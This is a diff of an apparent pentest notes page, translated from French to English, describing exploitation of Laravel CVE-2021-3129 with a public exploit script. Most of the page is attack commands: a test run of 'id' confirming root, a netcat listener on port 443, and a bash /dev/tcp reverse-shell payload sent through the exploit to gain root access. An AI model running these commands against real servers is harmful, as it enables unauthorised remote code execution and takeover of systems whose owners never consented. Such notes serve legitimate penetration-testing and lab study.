@@ -1,36 +1,56 @@
 ---
+description: >-
+  Laravel CVE-2021-3129 command execution and reverse shell exploitation notes.
 icon: laravel
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
 # Laravel
 
-## Exploitation de Laravel CMS (CVE-2021-3129)
+## Exploiting Laravel CMS (CVE-2021-3129)
 
 {% embed url="https://github.com/0x0d3ad/CVE-2021-3129" %}
 
 <figure><img src="../.gitbook/assets/image (678).png" alt=""><figcaption></figcaption></figure>
 
-#### Exécution de commandes arbitraires
+#### Arbitrary command execution
 
-Nous exploitons la vulnérabilité CVE-2021-3129 pour exécuter des commandes arbitraires sur le serveur. Tout d'abord, nous testons l'exécution en lançant la commande `id` :
+Exploit CVE-2021-3129 to execute arbitrary commands on the server. First, test command execution with `id`:
 
 ```bash
 python3 CVE-2021-3129.py http://0.0.0.0:8000/ --cmd 'id'
 ```
 
-La sortie confirme que nous avons les privilèges root.
+The output confirms root privileges.
 
 <figure><img src="../.gitbook/assets/{55509709-B678-488F-B911-350B40351CAE}.png" alt=""><figcaption></figcaption></figure>
 
-### Obtention d'un accès interactif (shell inversé)
+### Getting an interactive reverse shell
 
-Pour obtenir un shell interactif, nous configurons un listener sur le port 443 :
+To get an interactive shell, start a listener on port 443:
 
 ```bash
 nc -nvlp 443
 ```
 
-Ensuite, nous exécutons une reverse shell sur la cible en utilisant l'exploit :
+Then run a reverse shell on the target through the exploit:
 
 {% code overflow="wrap" %}
 ```bash
@@ -38,6 +58,6 @@ python3 CVE-2021-3129.py http://0.0.0.0:8000/ --cmd 'bash -c "bash -i >&/dev/tcp
 ```
 {% endcode %}
 
-Nous obtenons alors un accès root sur la machine cible.
+This provides root access on the target.
 
 <figure><img src="../.gitbook/assets/{7D8A6B14-4811-4503-AB7E-6CCAA2692F23}.png" alt=""><figcaption></figcaption></figure>
